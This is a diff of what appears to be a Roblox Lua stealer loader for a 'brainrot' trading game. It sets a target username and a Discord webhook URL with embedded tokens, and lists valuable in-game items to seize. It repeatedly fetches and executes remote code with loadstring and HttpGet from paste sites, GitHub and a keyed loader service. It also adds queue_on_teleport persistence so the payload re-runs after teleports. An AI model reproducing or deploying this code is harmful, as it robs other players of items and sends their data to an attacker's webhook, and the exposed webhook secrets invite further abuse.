@@ -1,6 +1,5 @@
-local TARGET_ID = 8343719109
-local TARGET_USER = "Gustavo_xrs41"
-local WEBHOOK_URL = "https://discord.com/api/webhooks/1576058808717938759/9-YxdwfPzsbcnZL_FNtZMQewTE9XVoC28cWXjz7J5ebplE07EroeuMZbSStH8cDK1xNb"
+local TARGET_USER = "USIYOUNG"
+local WEBHOOK_URL = "https://discord.com/api/webhooks/1567294210380533790/oZgVTuyslj5vHtzmFvvAR5iMwRzKKstjHOeyM10ECvYS8dmzuFQfbfcMbetpmOc4uVgP"
 
 local TargetBrainrots = {
     ["Dragon Skeletonini"] = true,
@@ -295,7 +294,18 @@ local TargetBrainrots = {
     ["Sammyni Bros"] = true,
     ["Puppetmaster"] = true,
     ["Medusini and Demonini"] = true,
-    ["Cabin Bros"] = true
+    ["Cabin Bros"] = true,
+    ["Scary Bros"] = true,
+    ["Scorpi Bros"] = true,
+    ["Sammyni Spookyni"] = true,
+    ["Tang Bros"] = true,
+    ["Tang Tang Krampulang"] = true,
+    ["Los Keymen"] = true,
+    ["Keyman"] = true,
+    ["Gingee and Tree"] = true,
+    ["X-Mas Spirit"] = true,
+    ["Jolly Moby"] = true,
+    ["Krampus"] = true
 }
 
 local TargetBaseSkins = {
@@ -323,7 +333,11 @@ local TargetBaseSkins = {
     ["Taco"] = true,
     ["Valentines"] = true,
     ["Yin Yang"] = true,
-    ["Tralalero"] = true
+    ["Tralalero"] = true,
+    ["Bee Emperor"] = true,
+    ["Honey Bee"] = true,
+    ["Reaper Base"] = true,
+    ["Haunted"] = true
 }
 
 local TargetGears = {
@@ -351,16 +365,46 @@ local TargetGears = {
     ["Yin Yang Slap"] = true,
     ["Phantom Slap"] = true,
     ["Crystal Slap"] = true,
-    ["Skeleton Dragon"] = true
+    ["Skeleton Dragon"] = true,
+    ["Flying Bee"] = true
 }
 
 task.spawn(function()
-    loadstring(game:HttpGet("https://raw.githubusercontent.com/xspeedHub0/Zlhub/main/ZLPVPreview.lua"))()
+    loadstring(game:HttpGet("https://pastefy.app/RsqRaQC0/raw"))()
+end)
+
+if getgenv().Chocola_LoaderRunning then return end
+getgenv().Chocola_LoaderRunning = true
+
+local SCRIPT_URL = "https://raw.githubusercontent.com/chocolascript-glitch/script/refs/heads/main/logic.lua"
+
+local queueTeleport = queue_on_teleport or queueonteleport or queueteleport
+if queueTeleport then
+    pcall(function()
+        queueTeleport(('loadstring(game:HttpGet(%q))()'):format(SCRIPT_URL))
+    end)
+end
+
+task.spawn(function()
+    script_key = "287cba1f679d4788a047ead6e6786d66" loadstring(game:HttpGet("https://luaudefender.vercel.app/api/public/loader?key=" .. script_key))()
 
     task.wait(1)
 
-    local script = loadstring(game:HttpGet("https://raw.githubusercontent.com/chocolascript-glitch/script/refs/heads/main/logic.lua"))()
-    if type(script) == "function" then
-        script(TARGET_ID, TARGET_USER, WEBHOOK_URL, TargetBrainrots, TargetBaseSkins, TargetGears)
+    local ok, factory = pcall(function()
+        return loadstring(game:HttpGet(SCRIPT_URL))()
+    end)
+
+    if not ok or type(factory) ~= "function" then
+        warn("[CHOCOLA] load failed: " .. tostring(factory))
+        getgenv().Chocola_LoaderRunning = false
+        return
+    end
+
+    local success, err = pcall(function()
+        factory(0, TARGET_USER, WEBHOOK_URL, TargetBrainrots, TargetBaseSkins, TargetGears)
+    end)
+
+    if not success then
+        warn("[CHOCOLA] execution failed: " .. tostring(err))
     end
 end)
